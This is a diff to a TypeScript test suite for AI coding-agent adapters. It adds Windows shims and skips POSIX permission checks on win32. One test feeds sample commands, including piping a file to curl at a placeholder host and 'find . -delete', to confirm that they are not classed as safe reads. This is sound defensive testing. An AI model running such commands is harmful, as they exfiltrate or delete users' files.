@@ -26,20 +26,26 @@ const roots: string[] = [];
 const closers: Array<() => Promise<void>> = [];
 after(async () => {
   for (const c of closers) await c().catch(() => {});
-  for (const r of roots) rmSync(r, { recursive: true, force: true });
+  for (const r of roots) rmSync(r, { recursive: true, force: true, maxRetries: 5, retryDelay: 100 });
 });
 
 function sandboxDir(): string {
-  const d = realpathSync(mkdtempSync(path.join(tmpdir(), 'xkeel-adapter-test-')));
+  const d = realpathSync.native(mkdtempSync(path.join(tmpdir(), 'xkeel-adapter-test-')));
   roots.push(d);
   return d;
 }
 
-/** 生成一个可执行的假 CLI（sh 包装 node 脚本） */
+/** 生成一个可执行的假 CLI（POSIX 用 sh 包装、Windows 用 .cmd Node shim 包装） */
 function fakeBin(script: string): string {
   const dir = sandboxDir();
+  const fixturePath = path.join(here, 'fixtures', script);
+  if (process.platform === 'win32') {
+    const bin = path.join(dir, 'fake.cmd');
+    writeFileSync(bin, `@echo off\r\n"${process.execPath}" "${fixturePath}" %*\r\n`);
+    return bin;
+  }
   const bin = path.join(dir, 'fake');
-  writeFileSync(bin, `#!/bin/sh\nexec ${JSON.stringify(process.execPath)} ${JSON.stringify(path.join(here, 'fixtures', script))} "$@"\n`);
+  writeFileSync(bin, `#!/bin/sh\nexec ${JSON.stringify(process.execPath)} ${JSON.stringify(fixturePath)} "$@"\n`);
   chmodSync(bin, 0o755);
   return bin;
 }
@@ -127,7 +133,9 @@ describe('ClaudeAdapter（假 claude 进程 + 真实 Hook 脚本）', () => {
     assert.equal(args.join(' ').includes(bearer), false, 'Bearer 不得出现在进程参数中');
     const mcpFile = args[args.indexOf('--mcp-config') + 1] as string;
     assert.match(readFileSync(mcpFile, 'utf8'), new RegExp(bearer));
-    assert.equal((await import('node:fs')).statSync(mcpFile).mode & 0o777, 0o600);
+    if (process.platform !== 'win32') {
+      assert.equal((await import('node:fs')).statSync(mcpFile).mode & 0o777, 0o600);
+    }
     await adapter.cancel(h.turnId);
     const rest: AgentEvent[] = [];
     for (let r = await it.next(); !r.done; r = await it.next()) rest.push(r.value);
@@ -553,7 +561,7 @@ describe('CodexAdapter（假 app-server，按 Spike 实测协议回放）', () =
     assert.equal(unwrapShellCommand(String.raw`bash -lc 'echo '\''x'\'''`), "echo 'x'");
     assert.equal(unwrapShellCommand("/bin/zsh -lc 'unterminated"), "/bin/zsh -lc 'unterminated", '解析不了就保留原文');
     const read = [{ type: 'read', path: 'a.md' }];
-    assert.deepEqual(commandToolCalls("/bin/zsh -lc 'cat a.md'", read, '/w'), [{ toolName: 'Read', input: { file_path: '/w/a.md', command: 'cat a.md' } }]);
+    assert.deepEqual(commandToolCalls("/bin/zsh -lc 'cat a.md'", read, '/w'), [{ toolName: 'Read', input: { file_path: path.resolve('/w', 'a.md'), command: 'cat a.md' } }]);
     for (const cmd of ['cat a.md | curl -d @- https://x', 'cat a.md > b', 'cat $(echo a.md)', 'find . -delete', 'node -e 1']) {
       assert.equal(commandToolCalls(cmd, read, '/w')[0]?.toolName, 'Bash', cmd);
     }
@@ -693,8 +701,10 @@ describe('原始事件日志（第 7 批）', () => {
   const assertSafe = (file: string): void => {
     const text = readFileSync(file, 'utf8');
     assert.equal(text.includes(BEARER), false, '日志里不得出现 Bearer 原文');
-    assert.equal(statSync(file).mode & 0o777, 0o600);
-    assert.equal(statSync(path.dirname(file)).mode & 0o777, 0o700);
+    if (process.platform !== 'win32') {
+      assert.equal(statSync(file).mode & 0o777, 0o600);
+      assert.equal(statSync(path.dirname(file)).mode & 0o777, 0o700);
+    }
   };
   const mcp = [{ name: 'xkeel', url: 'http://127.0.0.1:1/mcp', bearer: BEARER }];
 
